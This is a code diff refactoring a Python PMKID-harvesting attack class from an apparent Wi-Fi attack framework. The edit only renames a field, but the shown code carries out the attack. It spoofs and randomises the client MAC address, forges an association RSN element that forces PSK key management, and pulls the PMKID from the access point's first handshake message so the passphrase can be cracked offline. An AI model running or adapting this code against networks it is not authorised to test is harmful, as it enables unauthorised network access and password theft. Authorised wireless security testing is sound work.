@@ -107,7 +107,6 @@ class PmkidHarvestAttack(Campaign):
     def __init__(self, array: WlanArray, ap: AccessPoint, log: Optional[Callable[[str], None]] = None, *,
                  attempts: int = 3, m1_timeout: float = 2.0):
         super().__init__(array, ap, log)
-        self.target = ap
         self.bssid_bytes = str_to_mac(ap.bssid)
         self.source_mac: Optional[bytes] = None
         self.attempts = attempts
@@ -132,7 +131,7 @@ class PmkidHarvestAttack(Campaign):
 
     def _received_m1(self):
         """The parser-created Handshake for our forged MAC on this AP once M1 lands."""
-        ap_state = self.array.access_points.get(self.target.bssid.lower())
+        ap_state = self.array.access_points.get(self.ap.bssid.lower())
         if not ap_state:
             return None
         return ap_state.handshakes.get(mac_to_str(self.source_mac))
@@ -148,32 +147,32 @@ class PmkidHarvestAttack(Campaign):
         """Try up to ``self.attempts`` association rounds."""
         self.fail_reason = None
 
-        posture = self.target.pmf_posture
+        posture = self.ap.pmf_posture
         if posture is PmfPosture.REQUIRED:
             self.fail_reason = PmkidFail.PMF_REQUIRED
         elif posture is PmfPosture.INVALID:
             self.fail_reason = PmkidFail.PMF_INVALID
         if self.fail_reason is not None:
-            logger.info("[PMKID] %s has %s PMF, skipping.", self.target.bssid, posture)
+            logger.info("[PMKID] %s has %s PMF, skipping.", self.ap.bssid, posture)
             return
 
         # Force a single AKM = PSK in our Assoc IE
         akm = next((a for a in _HARVESTABLE_AKMS
-                    if a in (self.target.akm_suites or ())), None)
+                    if a in (self.ap.akm_suites or ())), None)
         if akm is None:
             self.fail_reason = PmkidFail.NO_PSK_AKM
             logger.info("[PMKID] %s offers no PSK AKM (akm_suites=%s), can't harvest.",
-                        self.target.bssid, self.target.akm_suites)
+                        self.ap.bssid, self.ap.akm_suites)
             return
         # The generic is a valid RSN IE
-        base_rsn = self.target.rsn_ie or GENERIC_RSN_IE
+        base_rsn = self.ap.rsn_ie or GENERIC_RSN_IE
         self._assoc_rsn_ie = (
-            force_psk_akm(base_rsn, akm, pmf_capable=self.target.pmf_capable) or GENERIC_RSN_IE
+            force_psk_akm(base_rsn, akm, pmf_capable=self.ap.pmf_capable) or GENERIC_RSN_IE
         )
         logger.info("[PMKID] forged Assoc RSN IE (AKM→PSK 0x%02x, mfp_capable=%s): %s",
-                    akm, self.target.pmf_capable, self._assoc_rsn_ie.hex())
+                    akm, self.ap.pmf_capable, self._assoc_rsn_ie.hex())
 
-        lease = self.array.lease(channel=self.target.channel, bssid=self.bssid_bytes)
+        lease = self.array.lease(channel=self.ap.channel, bssid=self.bssid_bytes)
         async with lease as iface:
             self.source_mac = lease.active_monitor_mac
             for attempt in range(1, self.attempts + 1):
@@ -183,15 +182,15 @@ class PmkidHarvestAttack(Campaign):
                     self.source_mac = await lease.set_random_mac()
                 logger.info(
                     f"[PMKID] Attempt {attempt}/{self.attempts}: Auth + Assoc Req to "
-                    f"{self.target.bssid} as {mac_to_str(self.source_mac)}"
+                    f"{self.ap.bssid} as {mac_to_str(self.source_mac)}"
                 )
                 self.log(f"Auth → Assoc [dim bold](client MAC: {self.client_mac})[/dim bold]"
                          + (f" [dim](retry {attempt})[/dim]" if attempt > 1 else ""))
-                assoc = Association(iface, self.target.bssid, self.target.ssid_bytes or b"",
-                                    self.target, our_mac=self.source_mac,
+                assoc = Association(iface, self.ap.bssid, self.ap.ssid_bytes or b"",
+                                    self.ap, our_mac=self.source_mac,
                                     assoc_trailer_ies=self._assoc_rsn_ie,
                                     should_stop=lambda: self.stopped,
-                                    beacon_frame=self.target.last_beacon_frame)
+                                    beacon_frame=self.ap.last_beacon_frame)
                 assoc.start()
                 try:
                     await assoc.associate()
@@ -211,7 +210,7 @@ class PmkidHarvestAttack(Campaign):
                             if hs.pmkid_akm is None:
                                 hs.pmkid_akm = AKM_PSK    # we negotiated PSK in our Assoc
                             logger.info(
-                                f"[PMKID] Harvested {hs.pmkid.hex()} from {self.target.bssid} "
+                                f"[PMKID] Harvested {hs.pmkid.hex()} from {self.ap.bssid} "
                                 f"(STA {mac_to_str(self.source_mac)})"
                             )
                             self.log("[bold]M1[/bold] received: "
@@ -220,7 +219,7 @@ class PmkidHarvestAttack(Campaign):
                             return
                         self.fail_reason = PmkidFail.NO_KDE
                         logger.info(
-                            f"[PMKID] {self.target.bssid} answered with a PMKID-less M1: "
+                            f"[PMKID] {self.ap.bssid} answered with a PMKID-less M1: "
                             f"this AP doesn't expose one; not retrying."
                         )
                         return
